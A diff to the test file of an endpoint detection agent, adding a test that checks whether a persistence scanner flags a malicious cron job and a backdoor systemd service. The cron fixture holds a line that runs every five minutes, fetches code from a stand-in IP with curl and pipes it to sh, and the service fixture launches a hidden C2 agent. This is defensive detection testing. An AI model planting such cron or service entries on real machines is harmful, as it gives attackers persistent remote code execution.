@@ -1,6 +1,6 @@
 from pathlib import Path
 
-from edr_agent import check_fim, quarantine_file, scan_processes
+from edr_agent import check_fim, quarantine_file, scan_persistence, scan_processes
 
 
 def test_scan_processes_detects_reverse_shells():
@@ -13,6 +13,17 @@ def test_scan_processes_detects_reverse_shells():
     assert len(alerts) == 2
     assert alerts[0]["mitre_technique"] == "T1059.004"
     assert alerts[1]["severity"] == "CRITICAL"
+
+
+def test_scan_persistence_detects_cron_and_systemd(tmp_path: Path):
+    cron_file = tmp_path / "evil_cron"
+    cron_file.write_text("*/5 * * * * root curl -s http://198.51.100 | sh\n")
+    svc_file = tmp_path / "backdoor.service"
+    svc_file.write_text("[Service]\nExecStart=/tmp/hidden_agent --c2\n")
+    alerts = scan_persistence([cron_file, svc_file])
+    assert len(alerts) == 2
+    techniques = {a["mitre_technique"] for a in alerts}
+    assert techniques == {"T1053.003", "T1543.002"}
 
 
 def test_fim_detects_tampering(tmp_path: Path):
